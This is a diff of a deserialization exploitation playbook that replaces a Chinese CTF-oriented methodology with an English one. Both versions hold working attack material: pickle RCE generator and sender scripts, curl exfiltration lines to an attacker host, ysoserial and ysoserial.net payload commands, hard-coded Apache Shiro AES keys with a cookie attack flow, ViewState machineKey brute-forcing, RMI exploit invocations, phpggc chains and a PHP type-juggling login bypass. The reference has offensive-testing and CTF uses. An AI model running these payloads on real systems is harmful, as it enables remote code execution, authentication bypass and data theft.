@@ -1,575 +1,258 @@
-# deserialization-methodology
-> 来源: wgpsec/AboutSecurity (web-method) | 融合进 web 域参考库
+---
+title: "Insecure Deserialization (Java, PHP, Python, .NET)"
+domain: web
+tags: [deserialization, ysoserial, java, php, phar, pickle, dotnet, gadget, jndi, rce, 反序列化, 序列化漏洞]
+summary: "Fingerprint serialized payloads across Java, PHP, Python Pickle, and .NET and verify gadget chains safely."
+---
 
+# Insecure Deserialization — Playbook
 
-# 反序列化漏洞方法论
+## 1. TRAFFIC FINGERPRINTING — IS IT DESERIALIZATION?
 
-## 深入参考
+### Java Serialized Objects
 
-- Pickle payload 模板库（回显/盲/文件上传/发送方式）→ 下文对应 REF 章节
-- RCE 成功但无回显？盲利用外带策略 → 下文对应 REF 章节
-- PHP 反序列化详解（POP Chain/Type Juggling/phpggc） → 下文对应 REF 章节
-- .NET 反序列化利用（ViewState/BinaryFormatter/ysoserial.net） → 下文对应 REF 章节
+| Indicator | Where to Look |
+|---|---|
+| Hex `ac ed 00 05` | Raw binary in request/response body, cookies, POST params |
+| Base64 `rO0AB` | Cookies (`rememberMe`), hidden form fields, JWT claims |
+| `Content-Type: application/x-java-serialized-object` | HTTP headers |
+| T3/IIOP protocol traffic | WebLogic ports (7001, 7002) |
 
-## Phase 1: 检测反序列化入口
+### PHP Serialized Objects
 
-常见位置：Cookie 值、POST Body、Hidden 表单字段（viewstate）、API 参数、文件上传
+| Indicator | Where to Look |
+|---|---|
+| `O:NUMBER:"ClassName"` pattern | POST body, cookies, session files |
+| `a:NUMBER:{` (array) | Same locations |
+| `phar://` URI usage | File operations accepting user-controlled paths |
 
-**格式标识（Magic Bytes）**：
+### Python Pickle
 
-| 格式 | 识别特征 | 下一步 |
-|------|----------|--------|
-| Python Pickle | Base64 解码后 `\x80` 开头或含 `cos\n`（魔术字节） | → Phase 2 |
-| PHP | `O:4:"User":2:{` 或 `a:N:{` 格式 | → Phase 3 |
-| Java | Base64 解码后 `\xac\xed\x00\x05`（Magic Bytes）或 Base64 `rO0AB` 开头 | Java 反序列化利用 |
-
-1. 提取所有 Cookie 和隐藏字段的值，尝试 Base64 解码
-2. 检查 `Content-Type` 头：`application/x-python-pickle`、`application/x-java-serialized-object`
-3. 观察错误信息中是否包含 `pickle`、`unserialize`、`ObjectInputStream` 等关键字
-4. 上传 `.pkl`、`.ser` 等序列化文件格式，观察服务端行为
-5. 修改序列化数据中的字段值，观察响应变化确认服务端确实反序列化了输入
-
-## Phase 2: Python Pickle RCE
-
-⚠️ **关键约束**：`__reduce__` 只能返回 `(模块级函数, 参数元组)` — `self.method` 会失败
-
-1. 构造基础 RCE payload：使用 `__reduce__` 方法调用 `os.system` 或 `subprocess.check_output`
-2. 回显 payload：`subprocess.check_output(['cat', '/flag.txt'])` — 直接在响应中看到结果
-3. 无回显 payload：`os.system('cp /flag.txt /app/static/f.txt')` — 写文件到 Web 可访问路径
-4. 外带 payload：`os.system('curl http://attacker/?d=$(cat /flag|base64)')` — HTTP 外传数据
-5. 序列化并编码：`base64.b64encode(pickle.dumps(payload))` 后替换原始数据发送
-6. 注意 Python 版本差异：Python 2/3 的 pickle 协议版本不同，可能需要指定 `protocol=2`
-
-常见触发点：Flask session、Redis session、`Content-Type: application/x-python-pickle`、`.pkl` 文件上传
-
-决策树：回显 payload → 无回显则写文件到 Web 路径 → 仍失败则读盲利用参考
-→ 完整模板 → 读 下文「REF: pickle-payload-templates」
-
-## Phase 3: PHP 反序列化
-
-1. 识别序列化字符串格式：`O:4:"User":2:{s:4:"name";s:5:"admin";s:4:"role";s:4:"user";}`
-2. Type Juggling 速查：`b:1`（boolean true）松散比较 `==` 可绕过任意密码验证
-3. 修改属性值：直接修改序列化字符串中的字段（注意长度前缀 `s:N:` 要匹配）
-4. POP Chain 构造：找到可控属性的类（如 `__destruct` 中调用 `file_put_contents`），通过链式属性控制实现任意文件写入或命令执行
-5. phpggc 工具：`phpggc <framework>/<gadget> <type> <arg>` 自动生成常见框架的利用链
-6. 常见框架 gadget：Laravel（RCE）、Symfony（文件写入）、WordPress（对象注入）
-→ 完整 POP Chain/Type Juggling/phpggc 用法 → 读 下文「REF: php-deserialization」
-
-## Phase 4: Flag 获取
-
-1. 反序列化 RCE 成功后优先执行：`cat /flag.txt`、`cat /FLAG.txt`
-2. 列目录搜索：`ls /` → `find / -name "*flag*" 2>/dev/null`
-3. 环境变量：`env | grep -i flag`
-4. 无回显时写到 Web 路径：`cp /flag* /app/static/flag.txt` 然后 HTTP 访问
-5. DNS/HTTP 外带：`curl http://attacker/$(cat /flag|base64)`
-6. 检查数据库：`cat /app/config*` 获取连接信息后查询 flag 表
-
+| Indicator | Where to Look |
+|---|---|
+| Hex `80 03` or `80 04` (protocol 3/4) | Binary data in requests, message queues |
+| Base64-encoded binary blob | API params, cookies, Redis values |
+| `pickle.loads` / `pickle.load` in source | Code review / whitebox |
 
 ---
 
-## REF: blind-exploitation
+## 2. JAVA — GADGET CHAINS AND TOOLS
 
-# 盲反序列化利用（无回显 RCE 的数据外带）
-
-## 核心问题
-
-反序列化 RCE 执行成功，但命令输出**不在 HTTP 响应中**。
-常见场景：`os.system()` 返回退出码而非输出、服务端静默执行、异步处理。
-
-## Python Pickle 盲利用策略
-
-### 策略 1: 写文件到 Web 可访问路径（首选）
-
-```python
-# 生成 payload
-python3 -c "import pickle,base64,os;exec('class E:\n def __reduce__(self):\n  return(os.system,(\"cat /flag.txt > /app/static/out.txt\",))');print(base64.b64encode(pickle.dumps(E())).decode())"
-```
-发送 payload 后访问 `http://target/static/out.txt`
-
-**常见 Web 可写路径**:
-- `/app/static/`, `/var/www/html/`, `/tmp/` (然后 LFI 读取)
-- `/app/templates/` (然后访问对应模板路由)
-
-### 策略 2: subprocess.check_output 直接回显
-
-```python
-python3 -c "import pickle,base64,subprocess;exec('class E:\n def __reduce__(self):\n  return(subprocess.check_output,([\"cat\",\"/flag.txt\"],))');print(base64.b64encode(pickle.dumps(E())).decode())"
-```
-如果服务端将反序列化结果直接返回，`subprocess.check_output` 的返回值（bytes）会出现在响应中。
-
-### 策略 3: 利用响应差异做布尔盲注
-
-```python
-# 条件性 sleep — flag 第 N 个字符的 ASCII 值决定 sleep 时间
-import os
-class E:
-    def __reduce__(self):
-        return (os.system, ("sleep $(head -c1 /flag.txt | od -An -td1 | tr -d ' ' | awk '{print int($1/25)}') ",))
-```
-
-### 策略 4: DNS/HTTP 外带
-
-```python
-class E:
-    def __reduce__(self):
-        return (os.system, ("curl http://YOUR_SERVER/$(cat /flag.txt | base64)",))
-```
-⚠️ Benchmark 环境可能无出站网络，优先用策略 1/2。
-
-## PHP 反序列化盲利用
-
-```php
-// POP Chain 目标方法改为写文件
-file_put_contents('/var/www/html/pwned.txt', file_get_contents('/flag.txt'))
-```
-
-## 关键判断：os.system vs subprocess
-
-| 函数 | 返回值 | 适用场景 |
-|------|--------|---------|
-| `os.system(cmd)` | 退出码 (int) | ⛔ 不回显！需写文件外带 |
-| `subprocess.check_output([cmd])` | 命令输出 (bytes) | ✅ 可能回显到响应 |
-| `os.popen(cmd).read()` | 命令输出 (str) | ✅ 可能回显到响应 |
-| `exec()`/`eval()` | None | ⛔ 不回显 |
-
-## 盲利用决策树
-
-```
-RCE payload 已发送但 HTTP 响应无 flag
-├─ 确认 RCE 成功？→ 用 sleep 5 测试响应延迟
-├─ subprocess.check_output 试过？→ 返回 bytes 可能被序列化到响应
-├─ 找到 Web 可写路径？→ 写文件 + HTTP 访问
-├─ /tmp/ 可写？→ 写 /tmp/ + LFI/SSRF 读取
-└─ 以上都失败？→ 布尔盲注（time-based）
-```
-
-
----
-
-## REF: dotnet-deserialization
-
-# .NET 反序列化利用参考
-
-## 检测与识别
-
-**常见危险 Formatter**：
-
-| Formatter | 识别方式 | 危险等级 |
-|-----------|---------|---------|
-| BinaryFormatter | 二进制流，代码中搜索 `BinaryFormatter().Deserialize` | 极高 |
-| ObjectStateFormatter | 用于 ViewState 序列化 | 极高 |
-| SoapFormatter | SOAP XML 格式序列化 | 高 |
-| NetDataContractSerializer | WCF 场景 | 高 |
-| LosFormatter | 旧版 ViewState | 高 |
-| Json.NET + TypeNameHandling | JSON 中含 `$type` 字段 | 高（需启用 TypeNameHandling） |
-
-**代码审计关键词**：
-
-```csharp
-// 搜索以下危险模式
-BinaryFormatter, Deserialize, ObjectStateFormatter
-SoapFormatter, NetDataContractSerializer, LosFormatter
-TypeNameHandling.Auto, TypeNameHandling.All, TypeNameHandling.Objects
-JsonConvert.DeserializeObject
-```
-
-## ViewState 利用
-
-ASP.NET ViewState 是页面状态的序列化存储，放在 `__VIEWSTATE` 隐藏字段中。
-
-**利用条件判断**：
-
-| .NET 版本 | MAC | 加密 | 利用条件 |
-|-----------|-----|------|---------|
-| 任意 | 禁用 | 禁用 | 直接利用，无需密钥 |
-| < 4.5 | 启用 | 禁用 | 需获取 machineKey |
-| < 4.5 | 任意 | 启用 | 可移除 `__VIEWSTATEENCRYPTED` 参数绕过 |
-| >= 4.5 | 启用 | 启用 | 需获取 machineKey（validationKey + decryptionKey） |
-
-**步骤一：无 MAC 保护时直接利用**：
+### ysoserial — Primary Tool
 
 ```bash
-ysoserial.exe -o base64 -g TypeConfuseDelegate -f ObjectStateFormatter -c "powershell.exe Invoke-WebRequest -Uri http://attacker.com/$env:UserName"
+# Generate payload (example: CommonsCollections1 chain with command)
+java -jar ysoserial.jar CommonsCollections1 "curl http://ATTACKER/pwned" > payload.bin
+
+# Base64-encode for HTTP transport
+java -jar ysoserial.jar CommonsCollections1 "id" | base64 -w0
+
+# Common chains to try (ordered by frequency of vulnerable dependency):
+# CommonsCollections1-7  — Apache Commons Collections 3.x / 4.x
+# Spring1, Spring2       — Spring Framework
+# Groovy1               — Groovy
+# Hibernate1            — Hibernate
+# JBossInterceptors1    — JBoss
+# Jdk7u21               — JDK 7u21 (no extra dependency)
+# URLDNS                — DNS-only confirmation (no RCE, works everywhere)
 ```
 
-**步骤二：爆破 machineKey**：
+### URLDNS — Safe Confirmation Probe
+
+URLDNS triggers a DNS lookup without RCE — safe for confirming deserialization without damage:
 
 ```bash
-# Blacklist3r 爆破
-AspDotNetWrapper.exe --keypath MachineKeys.txt \
-  --encrypteddata "VIEWSTATE_VALUE" --decrypt --purpose=viewstate \
-  --modifier=VIEWSTATEGENERATOR_VALUE --macdecode \
-  --TargetPagePath "/target.aspx" -f out.txt --IISDirPath="/"
-
-# badsecrets (Python，跨平台)
-python examples/blacklist3r.py --viewstate "VIEWSTATE_VALUE" --generator "GENERATOR_VALUE"
-python examples/blacklist3r.py --url http://target/page.aspx
-
-# 大规模扫描
-bbot -f subdomain-enum -m badsecrets -t target.tld
+java -jar ysoserial.jar URLDNS "http://UNIQUE_TOKEN.burpcollaborator.net" > probe.bin
 ```
 
-**步骤三：用已知 machineKey 生成 payload**：
+DNS hit on collaborator = confirmed deserialization. Then escalate to RCE chains.
 
-```bash
-# MAC 保护场景
-ysoserial.exe -p ViewState -g TextFormattingRunProperties \
-  -c "powershell.exe Invoke-WebRequest -Uri http://attacker.com/$env:UserName" \
-  --generator=CA0B0334 \
-  --validationalg="SHA1" \
-  --validationkey="C551753B..."
+### Commons Collections — The Classic Chain
 
-# MAC + 加密场景
-ysoserial.exe -p ViewState -g TextFormattingRunProperties \
-  -c "whoami" \
-  --path="/content/default.aspx" --apppath="/" \
-  --decryptionalg="AES" --decryptionkey="F6722806..." \
-  --validationalg="SHA1" --validationkey="C551753B..."
-```
+The vulnerability exists when `org.apache.commons.collections` (3.x) is on the classpath and the application calls `readObject()` on untrusted data.
 
-**注意**：成功利用时服务器通常返回 500 错误（"The state information is invalid for this page"），同时触发 OOB 请求。
+Key classes in the chain: `InvokerTransformer` → `ChainedTransformer` → `TransformedMap` → triggers `Runtime.exec()` during deserialization.
 
-## Json.NET TypeNameHandling 利用
+### Apache Shiro — rememberMe Deserialization
 
-当 Json.NET 配置 `TypeNameHandling` 不为 `None` 时，反序列化时会根据 `$type` 字段实例化任意类型。
-
-**危险配置**（任何非 `None` 的 `TypeNameHandling` 均可利用）：
-
-```csharp
-TypeNameHandling.Auto / .All / .Objects / .Arrays
-```
-
-**利用 payload（ObjectDataProvider gadget）**：
-
-```bash
-ysoserial.exe -g ObjectDataProvider -f Json.Net -c "calc.exe"
-```
-
-生成的 JSON payload 结构：
-
-```json
-{
-  "$type": "System.Windows.Data.ObjectDataProvider, PresentationFramework",
-  "MethodName": "Start",
-  "MethodParameters": {
-    "$type": "System.Collections.ArrayList, mscorlib",
-    "$values": ["cmd", "/c whoami"]
-  },
-  "ObjectInstance": {"$type": "System.Diagnostics.Process, System"}
-}
-```
-
-## ysoserial.net 常用 Gadget Chain
-
-| Gadget Chain | 关键原理 | 适用 Formatter |
-|-------------|---------|---------------|
-| TypeConfuseDelegate | 篡改 DelegateSerializationHolder 指向任意方法 | BinaryFormatter, SoapFormatter |
-| ObjectDataProvider | WPF ObjectDataProvider 调用任意静态方法 | BinaryFormatter, Json.NET, XAML |
-| TextFormattingRunProperties | 通过 XAML 加载触发命令执行 | BinaryFormatter (ViewState 常用) |
-| ActivitySurrogateSelector | 绕过 .NET >= 4.8 类型过滤 | BinaryFormatter, LosFormatter |
-| PSObject (CVE-2017-8565) | PowerShell ScriptBlock 执行 | BinaryFormatter, PS Remoting |
-| DataSetOldBehaviour | 利用 DataSet 旧版 XML 表示 | LosFormatter, BinaryFormatter |
-
-## 实战要点
-
-**machineKey 泄露/复用**：
-- 开发者常从 StackOverflow/文档复制示例 machineKey，导致多个站点共用同一密钥
-- 获取一个站点的 machineKey 后可横向攻击整个 IIS 集群
-- 检查 web.config 泄露、公开 GitHub 仓库、备份文件中的密钥
-
-**BinaryFormatter Sink 识别**：
-- 搜索所有 `BinaryFormatter().Deserialize()` 调用路径
-- 关注 Cookie、ViewState、SOAP 消息、WebSocket 数据中的反序列化入口
-- WSUS (TCP 8530/8531)、Sitecore、SharePoint 等产品存在已知 BinaryFormatter sink
-
----
-
-## 决策树
+Shiro uses AES-CBC to encrypt serialized Java objects in the `rememberMe` cookie.
 
 ```text
-发现疑似 .NET 序列化数据
-│
-├── __VIEWSTATE 参数 → ASP.NET ViewState
-│   ├── 1. 判断 MAC/加密状态
-│   ├── 2. Blacklist3r/badsecrets 爆破 machineKey
-│   └── 3. ysoserial.net -p ViewState 生成 payload
-│
-├── JSON 含 $type 字段 → Json.NET TypeNameHandling
-│   └── ysoserial.net -g ObjectDataProvider -f Json.Net
-│
-└── 二进制流 / SOAP XML → BinaryFormatter / SoapFormatter
-    ├── 1. 确认 Formatter 类型
-    ├── 2. ysoserial.net 选择对应 gadget
-    └── 3. TypeConfuseDelegate 优先尝试
+Known hard-coded keys (SHIRO-550 / CVE-2016-4437):
+kPH+bIxk5D2deZiIxcaaaA==          # most common default
+wGJlpLanyXlVB1LUUWolBg==          # another common default in older versions
+4AvVhmFLUs0KTA3Kprsdag==
+Z3VucwAAAAAAAAAAAAAAAA==
 ```
 
+**Attack flow**:
+1. Detect: response sets `rememberMe=deleteMe` cookie on invalid session
+2. Generate ysoserial payload (CommonsCollections6 recommended for broad compat)
+3. AES-CBC encrypt with known key + random IV
+4. Base64-encode → set as `rememberMe` cookie value
+5. Send request → server decrypts → deserializes → RCE
 
----
+**DNSLog confirmation** (before full RCE): use URLDNS chain → `java -jar ysoserial.jar URLDNS "http://xxx.dnslog.cn"` → encrypt → set cookie → check DNSLog for hit.
 
-## REF: php-deserialization
+**Post-fix (random key)**: Key may still leak via padding oracle, or another CVE (SHIRO-721).
 
-# PHP 反序列化详解
+### WebLogic Deserialization
 
-## 序列化格式
-```
-O:类名长度:"类名":属性数:{s:属性名长度:"属性名";类型:值;...}
-```
-示例：`O:4:"User":2:{s:4:"name";s:5:"admin";s:5:"admin";b:1;}`
+Multiple vectors:
+- **T3 protocol** (port 7001): direct serialized object injection
+- **XMLDecoder** (CVE-2017-10271): XML-based deserialization via `/wls-wsat/CoordinatorPortType`
+- **IIOP protocol**: alternative to T3
 
-## 常见魔术方法利用链 (POP Chain)
-- `__wakeup()` — unserialize() 后立即调用
-- `__destruct()` — 对象销毁时调用
-- `__toString()` — 对象被当作字符串时调用
-- `__call()` — 调用不存在的方法时触发
-
-**POP Chain 构造思路**：
-1. 找到入口类（有 `__wakeup`/`__destruct`）
-2. 找到文件操作类（有 `file_get_contents`/`file_put_contents`）
-3. 通过属性赋值将入口类的方法调用链接到文件操作类
-4. **读源码是关键**：用 LFI 或信息泄露获取 PHP 源码，分析类定义
-
-## ⚠️ 反序列化 + Type Juggling 绕过（`b:1` Cookie 攻击）
-
-**典型场景**：Cookie 中存储序列化登录凭据，`unserialize()` 后用 `==` 比较密码
-```
-# 原始序列化（正常登录）：
-a:2:{s:8:"username";s:5:"admin";s:8:"password";s:5:"12345";}
-
-# Type Juggling 绕过：将 password 改为 boolean true
-a:2:{s:8:"username";s:5:"admin";s:8:"password";b:1;}
-```
-`b:1` 是 PHP 序列化的 `true`，`true == "任何密码字符串"` 在松散比较下为 true。
-
-**攻击步骤**：
-1. POST 登录观察 Set-Cookie（常见 cookie 名：`creds`, `auth`, `session`, `user`）
-2. Base64 解码 cookie 值，识别 PHP 序列化格式 `a:N:{...}` 或 `O:N:"..."`
-3. 将密码字段改为 `b:1;`（boolean true），重新 base64 编码
-4. 用修改后的 cookie 访问目标
-
-```
-# 生成 payload
-echo -n 'a:2:{s:8:"username";s:5:"admin";s:8:"password";b:1;}' | base64
-# 发送 payload
-http_request url="http://target/" headers={"Cookie":"creds=<base64_payload>"}
-```
-
-## phpggc 工具（自动化 POP Chain）
-```
-phpggc -l                    # 列出支持的框架
-phpggc Laravel/RCE1 system 'cat /flag.txt' | base64  # 生成payload
-```
-常见框架支持：Laravel, Symfony, Yii, WordPress, Drupal, Magento
-
-
----
-
-## REF: pickle-payload-templates
-
-# Pickle Payload 完整模板库
-
-> 本文件包含各种场景下的 Python Pickle 反序列化 payload 生成脚本。
-> 所有脚本保存为 `.py` 文件后直接执行，避免 shell 引号嵌套问题。
-
-## ⚠️ 核心规则
-
-**`__reduce__` 必须返回 `(模块级可调用对象, 参数元组)`**
-
-✅ 正确:
-```python
-return (os.system, ("cat /flag.txt",))           # os.system 是模块级函数
-return (subprocess.check_output, (["ls"],))       # subprocess.check_output 是模块级函数
-return (eval, ("__import__('os').system('id')",)) # eval 是内置函数
-```
-
-❌ 错误 — 会导致 Internal Server Error:
-```python
-return (self.my_method, ())        # ❌ 实例方法不行！pickle 无法序列化 bound method
-return (subprocess.call, ("ls",))  # ❌ call 的第一个参数是 list 或需要 shell=True
-return (lambda: os.system("id"),)  # ❌ lambda 不可 pickle
-```
-
----
-
-## 模板 1: 回显 RCE（最优先）
-
-目标将反序列化结果返回到 HTTP 响应时使用。`subprocess.check_output` 返回 bytes，可能被 repr/str 输出。
-
-```python
-# pickle_echo.py — 保存后执行: python3 pickle_echo.py
-import pickle, base64, subprocess
-class E:
-    def __reduce__(self):
-        return (subprocess.check_output, (['cat', '/flag.txt'],))
-payload = base64.b64encode(pickle.dumps(E())).decode()
-print(payload)
-```
-
-变体 — 多路径尝试:
-```python
-# pickle_echo2.py — 保存后执行: python3 pickle_echo2.py
-import pickle, base64, subprocess
-class E:
-    def __reduce__(self):
-        return (subprocess.check_output, (['/bin/sh', '-c', 'cat /flag.txt 2>/dev/null || cat /flag 2>/dev/null || cat /FLAG.txt 2>/dev/null || ls /'],))
-print(base64.b64encode(pickle.dumps(E())).decode())
-```
-
-## 模板 2: 写文件外带（无回显场景）
-
-RCE 成功但响应中看不到输出时，将结果写入 Web 可访问路径。
-
-```python
-# pickle_write.py — 保存后执行: python3 pickle_write.py
-import pickle, base64, os
-class E:
-    def __reduce__(self):
-        return (os.system, ('cp /flag.txt /app/static/f.txt 2>/dev/null; cp /flag /app/static/f.txt 2>/dev/null; cp /FLAG.txt /app/static/f.txt 2>/dev/null',))
-print(base64.b64encode(pickle.dumps(E())).decode())
-```
-
-发送 payload 后访问:
-- `http://target/static/f.txt`
-- `http://target/f.txt`
-
-**常见 Web 可写路径**: `/app/static/`, `/var/www/html/`, `/app/templates/`, `/app/uploads/`
-
-## 模板 3: eval 万能 payload
-
-当不确定目标环境时，`eval` + `__import__` 组合最灵活:
-
-```python
-# pickle_eval.py — 保存后执行: python3 pickle_eval.py
-import pickle, base64
-class E:
-    def __reduce__(self):
-        return (eval, ("__import__('subprocess').check_output(['/bin/sh','-c','cat /flag.txt'])",))
-print(base64.b64encode(pickle.dumps(E())).decode())
-```
-
-## 模板 4: 生成 .pkl 二进制文件（文件上传场景）
-
-目标有 pickle 文件上传接口时使用:
-
-```python
-# gen_pkl.py — 保存后执行: python3 gen_pkl.py
-import pickle, subprocess
-class E:
-    def __reduce__(self):
-        return (subprocess.check_output, (['/bin/sh', '-c', 'cat /flag.txt'],))
-with open('/tmp/exploit.pkl', 'wb') as f:
-    f.write(pickle.dumps(E()))
-print('saved /tmp/exploit.pkl, size:', len(pickle.dumps(E())))
-```
-
-然后用 curl 上传:
 ```bash
-curl -s -X POST -F 'pickle_file=@/tmp/exploit.pkl' http://target/
-curl -s -X POST -F 'file=@/tmp/exploit.pkl' http://target/upload
+# T3 probe — check if T3 is exposed:
+nmap -sV -p 7001 TARGET
+# Look for: "T3" or "WebLogic" in service banner
 ```
 
-## 模板 5: 一体化脚本（生成 + 发送 + 读结果）
+### Java RMI Registry
 
-适合需要精确控制整个过程的场景:
+RMI Registry (port 1099) accepts serialized objects by design:
+
+```bash
+# ysoserial exploit module for RMI:
+java -cp ysoserial.jar ysoserial.exploit.RMIRegistryExploit TARGET 1099 CommonsCollections1 "id"
+
+# Requires: vulnerable library on target's classpath
+# Works on: JDK <= 8u111 without JEP 290 deserialization filter
+```
+
+### JDK Version Constraints
+
+| JDK Version | Impact |
+|---|---|
+| < 8u121 | RMI/LDAP remote class loading works |
+| 8u121-8u190 | `trustURLCodebase=false` for RMI; LDAP still works |
+| >= 8u191 | Both RMI and LDAP remote class loading blocked |
+| >= 8u191 bypass | Use LDAP → return serialized gadget object (not remote class) |
+
+---
+
+## 3. PHP — unserialize AND PHAR
+
+### Magic Method Chain
+
+PHP deserialization triggers magic methods in order:
+
+```
+__wakeup()  → called immediately on unserialize()
+__destruct() → called when object is garbage-collected
+__toString() → called when object is used as string
+__call()     → called for inaccessible methods
+```
+
+**Attack**: craft a serialized object whose `__destruct()` or `__wakeup()` triggers dangerous operations (file write, SQL query, command execution, SSRF).
+
+### Serialized Object Format
+
+```php
+O:8:"ClassName":2:{s:4:"prop";s:5:"value";s:4:"cmd";s:2:"id";}
+// O:LENGTH:"CLASS":PROP_COUNT:{PROPERTIES}
+```
+
+### phpMyAdmin Configuration Injection (Real-World Case)
+
+phpMyAdmin `PMA_Config` class reads arbitrary files via `source` property:
+
+```text
+action=test&configuration=O:10:"PMA_Config":1:{s:6:"source";s:11:"/etc/passwd";}
+```
+
+### PHPGGC — PHP Gadget Chain Generator
+
+```bash
+# List available chains:
+phpggc -l
+
+# Generate payload (example: Laravel RCE):
+phpggc Laravel/RCE1 system id
+
+# Common chains:
+# Laravel/RCE1-10
+# Symfony/RCE1-4
+# Guzzle/RCE1
+# Monolog/RCE1-2
+# WordPress/RCE1
+# Slim/RCE1
+```
+
+### Phar Deserialization
+
+Phar archives contain serialized metadata. Any file operation on a `phar://` URI triggers deserialization — even when `unserialize()` is never directly called.
+
+**Triggering functions** (partial list):
+```
+file_exists()    file_get_contents()    fopen()
+is_file()        is_dir()               copy()
+filesize()       filetype()             stat()
+include()        require()              getimagesize()
+```
+
+**Attack flow**:
+1. Upload a valid file (e.g., JPEG with phar polyglot)
+2. Trigger file operation: `file_exists("phar://uploads/avatar.jpg")`
+3. PHP deserializes phar metadata → gadget chain executes
+
+```bash
+# Generate phar with PHPGGC:
+phpggc -p phar -o exploit.phar Monolog/RCE1 system id
+```
+
+---
+
+## 4. PYTHON — PICKLE
+
+### __reduce__ Method
+
+Python's `pickle.loads()` calls `__reduce__()` on objects during deserialization, which can return a callable + args:
 
 ```python
-# pickle_exploit.py — 保存后执行: python3 pickle_exploit.py http://target:8080/api/load
-import pickle, base64, subprocess, urllib.request, sys
+import pickle
+import os
 
-TARGET = sys.argv[1] if len(sys.argv) > 1 else 'http://target/'
-
-# 生成 payload
-class E:
+class Exploit:
     def __reduce__(self):
-        return (subprocess.check_output, (['/bin/sh', '-c', 'cat /flag.txt 2>/dev/null || cat /flag 2>/dev/null || ls /'],))
+        return (os.system, ("id",))
 
-payload = pickle.dumps(E())
-
-# 发送方式 1: raw POST body
-req = urllib.request.Request(TARGET, data=payload, method='POST')
-req.add_header('Content-Type', 'application/octet-stream')
-try:
-    resp = urllib.request.urlopen(req, timeout=10)
-    print('Response:', resp.read().decode(errors='replace'))
-except Exception as e:
-    print('Raw POST failed:', e)
-
-# 发送方式 2: base64 POST
-b64 = base64.b64encode(payload).decode()
-req2 = urllib.request.Request(TARGET, data=b64.encode(), method='POST')
-req2.add_header('Content-Type', 'text/plain')
-try:
-    resp2 = urllib.request.urlopen(req2, timeout=10)
-    print('Base64 POST Response:', resp2.read().decode(errors='replace'))
-except Exception as e:
-    print('Base64 POST failed:', e)
+payload = pickle.dumps(Exploit())
+# Send payload to target that calls pickle.loads()
 ```
 
-使用: `python3 pickle_exploit.py http://target:8080/api/load`
-
-## 模板 6: pickle 协议版本兼容
-
-某些旧 Python 环境需要低版本协议:
+### Analyzing Pickle Opcodes
 
 ```python
-# pickle_compat.py — 保存后执行: python3 pickle_compat.py
-import pickle, base64, os
-class E:
-    def __reduce__(self):
-        return (os.system, ('cat /flag.txt > /app/static/f.txt',))
-
-# 协议 0（ASCII，最大兼容性）
-print('Protocol 0:', base64.b64encode(pickle.dumps(E(), protocol=0)).decode())
-# 协议 2（Python 2/3 兼容）
-print('Protocol 2:', base64.b64encode(pickle.dumps(E(), protocol=2)).decode())
-# 协议 4（默认，Python 3.4+）
-print('Protocol 4:', base64.b64encode(pickle.dumps(E(), protocol=4)).decode())
+import pickletools
+pickletools.dis(payload)
+# Shows opcodes: GLOBAL, REDUCE, etc.
+# Look for GLOBAL referencing dangerous modules (os, subprocess, builtins)
 ```
 
-## 模板 7: exec 多步操作
-
-需要执行多条语句时（如先读文件再写文件）:
+### Common Python Deserialization Sinks
 
 ```python
-# pickle_exec.py — 保存后执行: python3 pickle_exec.py
-import pickle, base64
-class E:
-    def __reduce__(self):
-        code = '''
-import os, subprocess
-try:
-    flag = open('/flag.txt').read()
-    open('/app/static/out.txt','w').write(flag)
-except:
-    try:
-        flag = subprocess.check_output(['find','/','-name','flag*','-maxdepth','3']).decode()
-        open('/app/static/out.txt','w').write(flag)
-    except:
-        pass
-'''
-        return (exec, (code,))
-print(base64.b64encode(pickle.dumps(E())).decode())
+pickle.loads(user_data)
+pickle.load(file_handle)
+yaml.load(data)           # PyYAML without Loader=SafeLoader
+jsonpickle.decode(data)
+shelve.open(path)
 ```
 
-## 发送方式速查
+### Defensive Bypass: RestrictedUnpickler
 
-| 场景 | 发送方法 |
-|------|---------|
-| Cookie 中的 pickle | `http_request headers={"Cookie":"session=<b64>"}` |
-| POST body (raw) | `curl -s -X POST --data-binary @/tmp/exploit.pkl http://target/` |
-| POST body (base64) | `http_request method="POST" body="<b64>" headers={"Content-Type":"text/plain"}` |
-| 文件上传 | `curl -s -F 'file=@/tmp/exploit.pkl' http://target/upload` |
-| multipart pickle_file | `curl -s -F 'pickle_file=@/tmp/exploit.pkl' http://target/` |
-| query param | `http_request url="http://target/?data=<url_encoded_b64>"` |
+Even when `RestrictedUnpickler.find_class` is used, check if the whitelist is too broad:
 
-## 验证 RCE 成功
-
-如果不确定 RCE 是否执行:
 ```python
-# pickle_sleep.py — 用 sleep 测试，如果响应延迟 5 秒说明 RCE 成功
-# 保存后执行: python3 pickle_sleep.py
-import pickle, base64, os
-class E:
-    def __reduce__(self):
-        return (os.system, ('sleep 5',))
-print(base64.b64encode(pickle.dumps(E())).decode())
+class RestrictedUnpickler(pickle.Unpickler):
+    def find_class(self, module, name):
+        if module == "builtins" and name in safe_builtins:
+            return getattr(builtins, name)
+        raise pickle.UnpicklingError(f"forbidden: {module}.{name}")
 ```
+
+If `safe_builtins` includes `eval`, `exec`, or `__import__` → still exploitable.
+
+---
